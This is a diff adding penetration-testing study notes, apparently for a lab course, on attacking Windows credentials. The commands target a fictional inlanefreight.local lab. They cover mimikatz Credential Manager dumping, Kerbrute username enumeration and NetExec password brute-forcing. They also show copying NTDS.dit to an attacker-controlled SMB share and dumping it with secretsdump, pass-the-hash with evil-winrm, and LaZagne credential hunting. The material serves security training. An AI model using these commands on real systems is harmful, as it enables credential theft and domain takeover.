@@ -258,3 +258,282 @@ We can then use hashcat to crack the NT hash
 ```
 sudo hashcat -m 1000 64f12cddaa88057e06a81b54e73b949b /usr/share/wordlists/rockyou.txt
 ```
+
+## Attacking Windows Credential Manager
+
+[Credential Manager](https://learn.microsoft.com/en-us/windows-server/security/windows-authentication/credentials-processes-in-windows-authentication#windows-vault-and-credential-manager) is a feature built into Windows since `Server 2008 R2` and `Windows 7`.
+
+Credentials are stored in special encrypted folders on the computer under the user and system profiles ([MITRE ATT\&CK](https://attack.mitre.org/techniques/T1555/004/)):
+
+* `%UserProfile%\AppData\Local\Microsoft\Vault\`
+* `%UserProfile%\AppData\Local\Microsoft\Credentials\`
+* `%UserProfile%\AppData\Roaming\Microsoft\Vault\`
+* `%ProgramData%\Microsoft\Vault\`
+* `%SystemRoot%\System32\config\systemprofile\AppData\Roaming\Microsoft\Vault\`
+
+Each vault folder contains a `Policy.vpol` file with AES keys (AES-128 or AES-256) that is protected by DPAPI. These AES keys are used to encrypt the credentials. Newer versions of Windows make use of `Credential Guard` to further protect the DPAPI master keys by storing them in secured memory enclaves ([Virtualization-based Security](https://learn.microsoft.com/en-us/windows-hardware/design/device-experiences/oem-vbs)).
+
+It is possible to export Windows Vaults to `.crd` files either via Control Panel or with the following command
+
+```
+rundll32 keymgr.dll,KRShowKeyMgr
+```
+
+We can use [cmdkey](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cmdkey) to enumerate the credentials stored in the current user's profile:
+
+```
+whoami
+cmdkey /list
+
+Currently stored credentials:
+
+    Target: WindowsLive:target=virtualapp/didlogical
+    Type: Generic
+    User: 02hejubrtyqjrkfi
+    Local machine persistence
+
+    Target: Domain:interactive=SRV01\mcharles
+    Type: Domain Password
+    User: SRV01\mcharles
+```
+
+Stored credentials are listed with the following format:
+
+| Key         | Value                                                                                                                                                      |
+| ----------- | ---------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| Target      | The resource or account name the credential is for. This could be a computer, domain name, or a special identifier.                                        |
+| Type        | The kind of credential. Common types are `Generic` for general credentials, and `Domain Password` for domain user logons.                                  |
+| User        | The user account associated with the credential.                                                                                                           |
+| Persistence | Some credentials indicate whether a credential is saved persistently on the computer; credentials marked with `Local machine persistence` survive reboots. |
+
+`Interactive` means that the credential is used for interactive logon sessions. Whenever we come across this type of credential, we can use `runas` to impersonate the stored user like so:
+
+```cmd-session
+runas /savecred /user:SRV01\mcharles cmd
+
+Attempting to start cmd as user "SRV01\mcharles" ...
+```
+
+### Extracting credentials with Mimikatz
+
+Even within `mimikatz`, there are multiple ways to attack these credentials - we can either dump credentials from memory using the `sekurlsa` module, or we can manually decrypt credentials using the `dpapi` module
+
+```
+mimikatz.exe
+
+  .#####.   mimikatz 2.2.0 (x64) #19041 Aug 10 2021 17:19:53
+ .## ^ ##.  "A La Vie, A L'Amour" - (oe.eo)
+ ## / \ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )
+ ## \ / ##       > https://blog.gentilkiwi.com/mimikatz
+ '## v ##'       Vincent LE TOUX             ( vincent.letoux@gmail.com )
+  '#####'        > https://pingcastle.com / https://mysmartlogon.com ***/
+
+mimikatz # privilege::debug
+Privilege '20' OK
+
+mimikatz # sekurlsa::credman
+
+...SNIP...
+
+Authentication Id : 0 ; 630472 (00000000:00099ec8)
+Session           : RemoteInteractive from 3
+User Name         : mcharles
+Domain            : SRV01
+Logon Server      : SRV01
+Logon Time        : 4/27/2025 2:40:32 AM
+SID               : S-1-5-21-1340203682-1669575078-4153855890-1002
+        credman :
+         [00000000]
+         * Username : mcharles@inlanefreight.local
+         * Domain   : onedrive.live.com
+         * Password : ...SNIP...
+
+...SNIP...
+```
+
+Note: Some other tools which may be used to enumerate and extract stored credentials included [SharpDPAPI](https://github.com/GhostPack/SharpDPAPI), [LaZagne](https://github.com/AlessandroZ/LaZagne), and [DonPAPI](https://github.com/login-securite/DonPAPI).
+
+## Attacking Active Directory and NTDS.dit
+
+| Username convention                 | Practical example for `Jane Jill Doe` |
+| ----------------------------------- | ------------------------------------- |
+| `firstinitiallastname`              | jdoe                                  |
+| `firstinitialmiddleinitiallastname` | jjdoe                                 |
+| `firstnamelastname`                 | janedoe                               |
+| `firstname.lastname`                | jane.doe                              |
+| `lastname.firstname`                | doe.jane                              |
+| `nickname`                          | doedoehacksstuff                      |
+
+We can often find the email structure by Googling the domain name, i.e., "@inlanefreight.com" and get some valid emails. From there, we can use a script to scrape various social media sites and mashup potential valid usernames. Some organizations try to obfuscate their usernames to prevent spraying, so they may alias their username like a907 (or something similar) back to joe.smith.
+
+Let's say we have done our research and gathered a list of names based on publicly available information. We will keep the list relatively short for the sake of this lesson because organizations can have a huge number of employees. Example list of names:
+
+* Ben Williamson
+* Bob Burgerstien
+* Jim Stevenson
+* Jill Johnson
+* Jane Doe
+
+We can create a custom list on our attack host using the names above
+
+We can manually create our list(s) or use an `automated list generator` such as the Ruby-based tool [Username Anarchy](https://github.com/urbanadventurer/username-anarchy) to convert a list of real names into common username formats
+
+```
+./username-anarchy -i /home/ltnbob/names.txt 
+```
+
+### Enumerating valid usernames with Kerbrute
+
+[Kerbrute](https://github.com/ropnop/kerbrute) can be used for brute-forcing, password spraying and username enumeration
+
+```shell-session
+./kerbrute_linux_amd64 userenum --dc 10.129.201.57 --domain inlanefreight.local names.txt
+
+...
+2025/04/25 09:17:11 >  [+] VALID USERNAME:       bwilliamson@inlanefreight.local
+```
+
+We can then launch a brute-force with NetExec:
+
+```
+netexec smb 10.129.201.57 -u bwilliamson -p /usr/share/wordlists/fasttrack.txt
+
+...
+SMB         10.129.201.57     445    DC01             [-] inlanefrieght.local\bwilliamson:winter2013 STATUS_LOGON_FAILURE 
+SMB         10.129.201.57     445    DC01             [-] inlanefrieght.local\bwilliamson:P@55w0rd STATUS_LOGON_FAILURE 
+SMB         10.129.201.57     445    DC01             [-] inlanefrieght.local\bwilliamson:P@ssw0rd! STATUS_LOGON_FAILURE 
+SMB         10.129.201.57     445    DC01             [+] inlanefrieght.local\bwilliamson:P@55w0rd! 
+```
+
+On any Windows operating system, an admin can navigate to `Event Viewer` and view the Security events to see the exact actions that were logged. This can inform decisions to implement stricter security controls and assist in any potential investigation that might be involved following a breach.
+
+### Capturing NTDS.dit
+
+Recall that `NTDS.dit` file is stored at `%systemroot%/ntds` on the domain controllers in a [forest](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/plan/using-the-organizational-domain-forest-model). The `.dit` stands for [directory information tree](https://docs.oracle.com/cd/E19901-01/817-7607/dit.html)
+
+We can connect to a target DC using the credentials we captured.
+
+```
+evil-winrm -i 10.129.201.57  -u bwilliamson -p 'P@55w0rd!'
+```
+
+Once connected, we can check to see what privileges `bwilliamson` has. We can start with looking at the local group membership using the command:
+
+```
+*Evil-WinRM* PS C:\> net localgroup
+```
+
+To make a copy of the NTDS.dit file, we need local admin (Administrators group) or Domain Admin (Domain Admins group) (or equivalent) rights
+
+```
+*Evil-WinRM* PS C:\> net user bwilliamson
+
+
+User name                    bwilliamson
+Full Name                    Ben Williamson
+...
+Local Group Memberships
+Global Group memberships     *Domain Users         *Domain Admins
+The command completed successfully.
+```
+
+This account has both Administrators and Domain Administrator rights which means we can do just about anything we want
+
+We can use `vssadmin` to create a [Volume Shadow Copy](https://docs.microsoft.com/en-us/windows-server/storage/file-server/volume-shadow-copy-service) (`VSS`) of the `C:` drive or whatever volume the admin chose when initially installing AD
+
+```
+*Evil-WinRM* PS C:\> vssadmin CREATE SHADOW /For=C:`
+```
+
+Before copying `NTDS.dit` to our attack host, we may want to use the technique we learned earlier to create an SMB share on our attack host
+
+Now, move the file from the target DC to the share on our attack host
+
+```
+*Evil-WinRM* PS C:\NTDS> cmd.exe /c move C:\NTDS\NTDS.dit \\10.10.15.30\CompData 
+```
+
+With the NTDS.dit file on our device, dump the hashes
+
+```
+impacket-secretsdump -ntds NTDS.dit -system SYSTEM LOCAL
+```
+
+### Faster: Using NetExec to capture NTDS.dit
+
+Alternatively, we may benefit from using NetExec to accomplish the same steps shown above, all with one command. This command allows us to utilize VSS to quickly capture and dump the contents of the NTDS.dit file conveniently within our terminal session.
+
+```shell-session
+netexec smb 10.129.201.57 -u bwilliamson -p P@55w0rd! -M ntdsutil
+```
+
+### Pass the Hash (PtH) considerations
+
+What is we can't crack the hash?
+
+We can still use hashes to attempt to authenticate with a system using a type of attack called `Pass-the-Hash` (`PtH`). A PtH attack takes advantage of the [NTLM authentication protocol](https://docs.microsoft.com/en-us/windows/win32/secauthn/microsoft-ntlm) to authenticate a user using a password hash
+
+```shell-session
+evil-winrm -i 10.129.201.57 -u Administrator -H 64f12cddaa88057e06a81b54e73b949b
+```
+
+## Credential Hunting in Windows
+
+In this day and age, there are search-centric features built into most applications and operating systems, so we can use this to our advantage on an engagement
+
+##### Key terms to search for
+
+* Passwords
+* Passphrases
+* Keys
+* Username
+* User account
+* Creds
+* Users
+* Passkeys
+* configuration
+* dbcredential
+* dbpassword
+* pwd
+* Login
+* Credentials
+
+##### LaZagne
+
+We can also take advantage of third-party tools like [LaZagne](https://github.com/AlessandroZ/LaZagne) to quickly discover credentials that web browsers or other installed applications may insecurely store
+
+| Module   | Description                                                                                       |
+| -------- | ------------------------------------------------------------------------------------------------- |
+| browsers | Extracts passwords from various browsers including Chromium, Firefox, Microsoft Edge, and Opera   |
+| chats    | Extracts passwords from various chat applications including Skype                                 |
+| mails    | Searches through mailboxes for passwords including Outlook and Thunderbird                        |
+| memory   | Dumps passwords from memory, targeting KeePass and LSASS                                          |
+| sysadmin | Extracts passwords from the configuration files of various sysadmin tools like OpenVPN and WinSCP |
+| windows  | Extracts Windows-specific credentials targeting LSA secrets, Credential Manager, and more         |
+| wifi     | Dumps WiFi credentials                                                                            |
+
+Once `LaZagne.exe` is on the target, we can open command prompt or PowerShell, navigate to the directory the file was uploaded to, and execute the following command:
+
+```
+C:\Users\bob\Desktop> start LaZagne.exe all
+```
+
+If we used the `-vv` option, we would see attempts to gather passwords from all LaZagne's supported software
+
+We can also use [findstr](https://docs.microsoft.com/en-us/windows-server/administration/windows-commands/findstr) to search from patterns across many types of files.
+
+```
+C:\> findstr /SIM /C:"password" *.txt *.ini *.cfg *.config *.xml *.git *.ps1 *.yml
+```
+
+Here are some other places we should keep in mind when credential hunting:
+
+* Passwords in Group Policy in the SYSVOL share
+* Passwords in scripts in the SYSVOL share
+* Password in scripts on IT shares
+* Passwords in `web.config` files on dev machines and IT shares
+* Password in `unattend.xml`
+* Passwords in the AD user or computer description fields
+* KeePass databases (if we are able to guess or crack the master password)
+* Found on user systems and shares
+* Files with names like `pass.txt`, `passwords.docx`, `passwords.xlsx` found on user systems, shares, and [Sharepoint](https://www.microsoft.com/en-us/microsoft-365/sharepoint/collaboration)
